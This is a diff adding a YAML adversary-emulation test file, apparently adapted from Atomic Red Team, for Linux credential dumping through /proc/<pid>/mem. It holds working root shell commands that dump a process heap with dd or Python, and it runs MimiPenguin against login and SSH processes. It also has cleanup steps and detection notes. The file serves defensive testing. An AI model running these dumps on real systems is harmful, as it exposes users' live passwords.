@@ -1,0 +1,193 @@
+attack_technique: T1003.007
+display_name: 'OS Credential Dumping: Proc Filesystem'
+tactics:
+  - credential-access
+description: |
+  Adversaries with root on Linux read other processes' memory through /proc/<pid>/maps and /proc/<pid>/mem to find credentials left in memory by login managers, keyrings, SSH and web servers. Dumps and findings are never stored in reports and are deleted afterwards.
+defenses:
+  - Restricting ptrace (kernel.yama.ptrace_scope) and auditing /proc/*/mem reads.
+tests:
+  - id: aedd8b53-13b0-4497-a0f5-9d4afd8fc4e7
+    name: Process heap dumped from /proc/<pid>/mem with dd
+    description: Starts a process holding a fake password, finds its heap in /proc/<pid>/maps and copies it out of
+      /proc/<pid>/mem with dd, then searches the copy for the password.
+    source:
+      type: art
+      art_guid: 7e91138a-8e74-456d-a007-973d67a0bb80
+      art_name: Dump individual process memory with sh (Local)
+      changes: The target script and memory dump are in a private folder instead of world-readable /tmp; the dump
+        is never stored in reports; cleanup stops the target, removes the folder and is verified; success checks the
+        planted 'password' was found in the dump.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      pid_term:
+        description: Unique text in the target process's command line.
+        type: string
+        default: SimTestT1003007
+    dependencies:
+      - check: '[ "$(id -u)" -eq 0 ]'
+        shell: sh
+        description: Running as root
+    sensitive_output: true
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1003.007"
+        mkdir -p "$d" && chmod 700 "$d" || exit 1
+        printf '%s\n' '#!/bin/sh' "sh -c 'echo \"The password is #{pid_term}\" && sleep 30' &" > "$d/target.sh"
+        sh "$d/target.sh"
+        sleep 1
+        PID=$(pgrep -n -f "#{pid_term}") || exit 1
+        echo "$PID" > "$d/pid"
+        HEAP_MEM=$(grep -E "^[0-9a-f-]* r" /proc/"$PID"/maps | grep heap | cut -d" " -f 1)
+        MEM_START=$((0x$(echo "$HEAP_MEM" | cut -d"-" -f1)))
+        MEM_STOP=$((0x$(echo "$HEAP_MEM" | cut -d"-" -f2)))
+        dd if=/proc/"$PID"/mem of="$d/heap.bin" ibs=1 skip="$MEM_START" count=$((MEM_STOP - MEM_START)) 2>/dev/null
+        grep -qi "password is" "$d/heap.bin" || exit 1
+    success_criteria: The password is found in the dumped heap.
+    cleanup:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1003.007"
+        [ -f "$d/pid" ] && kill "$(cat "$d/pid")" 2>/dev/null
+        rm -rf "$d"
+        true
+      verify: '[ ! -e "${TMPDIR:-/tmp}/simtest-T1003.007" ]'
+    analyst_notes:
+      triage: Reads of /proc/<pid>/mem and /proc/<pid>/maps by unrelated processes (auditd, EDR), dd or python reading
+        another process's memory, and MimiPenguin (strings over memory of gnome-keyring, sshd, vsftpd and others).
+      false_positives: Debuggers and crash handlers read process memory; root shells and scripts doing it are the
+        signal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/007/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.007/T1003.007.yaml
+
+  - id: cffc109c-f37b-4913-9492-ccd356c7b6bd
+    name: Process heap dumped from /proc/<pid>/mem with Python
+    description: Starts a process holding a fake password and dumps its heap with ART's dump_heap.py, which reads
+      /proc/<pid>/maps and /proc/<pid>/mem, then searches the dump.
+    source:
+      type: art
+      art_guid: 437b2003-a20d-4ed8-834c-4964f24eec63
+      art_name: Dump individual process memory with Python (Local)
+      changes: dump_heap.py comes from the hash-pinned manifest; The target script and memory dump are in a private
+        folder instead of world-readable /tmp; the dump is never stored in reports; cleanup stops the target, removes
+        the folder and is verified; success checks the planted 'password' was found in the dump.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      pid_term:
+        description: Unique text in the target process's command line.
+        type: string
+        default: SimTestT1003007
+    dependencies:
+      - tool: art-t1003-007-dumpheap
+      - check: '[ "$(id -u)" -eq 0 ]'
+        shell: sh
+        description: Running as root
+      - check: command -v python3 >/dev/null 2>&1 || command -v python >/dev/null 2>&1
+        shell: sh
+        description: Python is installed
+    sensitive_output: true
+    execute:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1003.007"
+        mkdir -p "$d" && chmod 700 "$d" || exit 1
+        printf '%s\n' '#!/bin/sh' "sh -c 'echo \"The password is #{pid_term}\" && sleep 30' &" > "$d/target.sh"
+        sh "$d/target.sh"
+        sleep 1
+        PID=$(pgrep -n -f "#{pid_term}") || exit 1
+        echo "$PID" > "$d/pid"
+        PY=$(command -v python3 || command -v python) || exit 1
+        "$PY" "#{tool:art-t1003-007-dumpheap}" "$PID" "$d/heap.bin" || exit 1
+        grep -qi "password is" "$d/heap.bin" || exit 1
+    success_criteria: The password is found in the dumped heap.
+    cleanup:
+      shell: sh
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1003.007"
+        [ -f "$d/pid" ] && kill "$(cat "$d/pid")" 2>/dev/null
+        rm -rf "$d"
+        true
+      verify: '[ ! -e "${TMPDIR:-/tmp}/simtest-T1003.007" ]'
+    analyst_notes:
+      triage: Reads of /proc/<pid>/mem and /proc/<pid>/maps by unrelated processes (auditd, EDR), dd or python reading
+        another process's memory, and MimiPenguin (strings over memory of gnome-keyring, sshd, vsftpd and others).
+      false_positives: Debuggers and crash handlers read process memory; root shells and scripts doing it are the
+        signal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/007/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.007/T1003.007.yaml
+
+  - id: 4aa886ad-0d77-4349-a214-9bf97a6b467d
+    name: Cleartext passwords searched for in memory with MimiPenguin
+    description: Runs MimiPenguin's shell script, which dumps the memory of processes known to hold login passwords
+      (gnome-keyring, LightDM, sshd, vsftpd, Apache) and searches it for cleartext credentials. Output is not stored
+      in reports.
+    source:
+      type: art
+      art_guid: a27418de-bdce-4ebd-b655-38f04842bf0c
+      art_name: Capture Passwords with MimiPenguin
+      changes: MimiPenguin comes from the hash-pinned manifest (release 2.0, as in ART); its output goes to a private
+        folder, is never stored in reports, and is deleted in cleanup, which is verified; ART also requires Python
+        2, which the shell script does not use; success checks the script ran (it finds nothing unless such a process
+        holds a password).
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: mimipenguin
+      - check: '[ "$(id -u)" -eq 0 ]'
+        shell: sh
+        description: Running as root
+      - check: command -v strings >/dev/null 2>&1
+        shell: sh
+        description: strings (binutils) is installed
+    sensitive_output: true
+    execute:
+      shell: bash
+      command: |
+        d="${TMPDIR:-/tmp}/simtest-T1003.007"
+        mkdir -p "$d" && chmod 700 "$d" || exit 1
+        bash "#{tool:mimipenguin}" > "$d/mimipenguin.txt" 2>&1; r=$?
+        echo "MimiPenguin exited $r; $(grep -c . "$d/mimipenguin.txt") lines of output"
+        [ $r -eq 0 ] || exit 1
+    success_criteria: MimiPenguin runs and searches memory.
+    cleanup:
+      shell: sh
+      command: rm -rf "${TMPDIR:-/tmp}/simtest-T1003.007"
+      verify: '[ ! -e "${TMPDIR:-/tmp}/simtest-T1003.007" ]'
+    analyst_notes:
+      triage: Reads of /proc/<pid>/mem and /proc/<pid>/maps by unrelated processes (auditd, EDR), dd or python reading
+        another process's memory, and MimiPenguin (strings over memory of gnome-keyring, sshd, vsftpd and others).
+        mimipenguin.sh, and dd over /proc/<pid>/mem of desktop and SSH processes.
+      false_positives: Debuggers and crash handlers read process memory; root shells and scripts doing it are the
+        signal.
+    references:
+      - https://attack.mitre.org/techniques/T1003/007/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1003.007/T1003.007.yaml
